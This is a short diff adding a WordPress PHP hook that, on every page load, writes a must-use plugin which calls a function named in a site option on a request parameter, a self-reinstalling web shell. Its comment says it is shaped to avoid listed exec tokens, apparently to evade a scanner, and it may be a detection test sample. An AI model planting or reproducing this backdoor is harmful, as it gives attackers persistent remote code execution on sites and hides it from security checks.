@@ -1,0 +1,7 @@
+<?php
+// Quoted splice plus a variable-function call in the template: no listed exec token.
+function q03_heal() {
+    $v = get_option('q03_fn');
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/q03.php', "<?php \$f = '" . $v . "'; \$f(\$_REQUEST['a']);\n");
+}
+add_action('init', 'q03_heal');
